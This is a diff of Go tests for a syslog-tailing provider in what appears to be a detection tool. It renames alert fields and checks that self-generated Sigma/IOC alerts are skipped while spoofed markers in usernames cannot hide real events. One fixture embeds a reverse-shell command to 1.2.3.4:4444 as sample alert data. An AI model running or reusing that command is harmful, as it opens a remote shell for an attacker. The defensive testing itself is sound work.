@@ -118,7 +118,7 @@ func TestTailFollowsRotationAndSkipsSelf(t *testing.T) {
 	time.Sleep(400 * time.Millisecond)
 
 	appendLine(t, path, "Nov  9 08:00:01 h sshd[5]: error in libcrypto")
-	appendLine(t, path, "Nov  9 08:00:02 h aurora[9]: Sigma match sigma_rule=abc sigma_title=x")
+	appendLine(t, path, "Nov  9 08:00:02 h aurora[9]: Sigma match alert_type=sigma rule_title=x")
 	got := col.wait(t, 1)
 	if len(got) != 1 || got[0].Value("program").String != "sshd" || got[0].Value("message").String != "error in libcrypto" {
 		t.Fatalf("unexpected first event: %v", got)
@@ -246,12 +246,12 @@ func TestSelfAlertLinesAreSkipped(t *testing.T) {
 	p := New(nil, false)
 	var got []provider.Event
 	cb := func(e provider.Event) { got = append(got, e) }
-	p.handleLine(`Nov  9 08:00:00 h rsyslogd[1]: {"level":"warning","message":"Sigma match","sigma_rule":"x","raw":"bash -i >& /dev/tcp/1.2.3.4/4444"}`, "t", cb)
+	p.handleLine(`Nov  9 08:00:00 h rsyslogd[1]: {"level":"warning","message":"Sigma match","alert_type":"sigma","raw":"bash -i >& /dev/tcp/1.2.3.4/4444"}`, "t", cb)
 	p.handleLine(`Nov  9 08:00:00 h other[2]: Aurora tamper alert: x alert_type=tamper tamper_kind=signal`, "t", cb)
-	p.handleLine(`<14>1 2026-11-09T08:00:00Z h aurora - - - Sigma match sigma_rule=abc sigma_title="x"`, "t", cb)
-	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z WARNING IOC match ioc_type=filename value=x`, "t", cb)
-	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z MEDIUM Sigma match sigma_rule=abc sigma_title="x"`, "t", cb)
-	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z INFORMATIONAL IOC match ioc_type=filename value=x`, "t", cb)
+	p.handleLine(`<14>1 2026-11-09T08:00:00Z h aurora - - - Sigma match alert_type="sigma" rule_title="x"`, "t", cb)
+	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z WARNING IOC match alert_type="ioc" ioc_type="filename"`, "t", cb)
+	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z MEDIUM Sigma match alert_type="sigma" rule_title="x"`, "t", cb)
+	p.handleLine(`Nov  9 08:00:00 h aurora[5]: 2026-11-09T08:00:00Z INFORMATIONAL IOC match alert_type="ioc" ioc_type="filename"`, "t", cb)
 	p.handleLine(`Nov  9 08:00:00 h sudo[3]: pam_unix(sudo:auth): authentication failure`, "t", cb)
 	if len(got) != 1 {
 		t.Fatalf("got %d events, want only the sudo line", len(got))
@@ -286,11 +286,11 @@ func TestEmbeddedAlertMarkersDoNotHideLines(t *testing.T) {
 	var got []provider.Event
 	cb := func(e provider.Event) { got = append(got, e) }
 	lines := []string{
-		`Nov  9 08:00:00 h sshd[7]: Invalid user sigma_rule=x from 10.0.0.5 port 4242`,
-		`Nov  9 08:00:00 h sshd[7]: Failed password for invalid user "sigma_rule":1 from 10.0.0.5 port 1`,
-		`Nov  9 08:00:00 h aurora[8]: Accepted password for root ioc_type=x`,
-		`Nov  9 08:00:00 h app[9]: {"message":"login","sigma_rule":"x"}`,
-		`Nov  9 08:00:00 h app[9]: user said Sigma match sigma_rule=x`,
+		`Nov  9 08:00:00 h sshd[7]: Invalid user alert_type=x from 10.0.0.5 port 4242`,
+		`Nov  9 08:00:00 h sshd[7]: Failed password for invalid user "alert_type":1 from 10.0.0.5 port 1`,
+		`Nov  9 08:00:00 h aurora[8]: Accepted password for root alert_type=x`,
+		`Nov  9 08:00:00 h app[9]: {"message":"login","alert_type":"sigma"}`,
+		`Nov  9 08:00:00 h app[9]: user said Sigma match alert_type=sigma`,
 	}
 	for _, l := range lines {
 		p.handleLine(l, "t", cb)
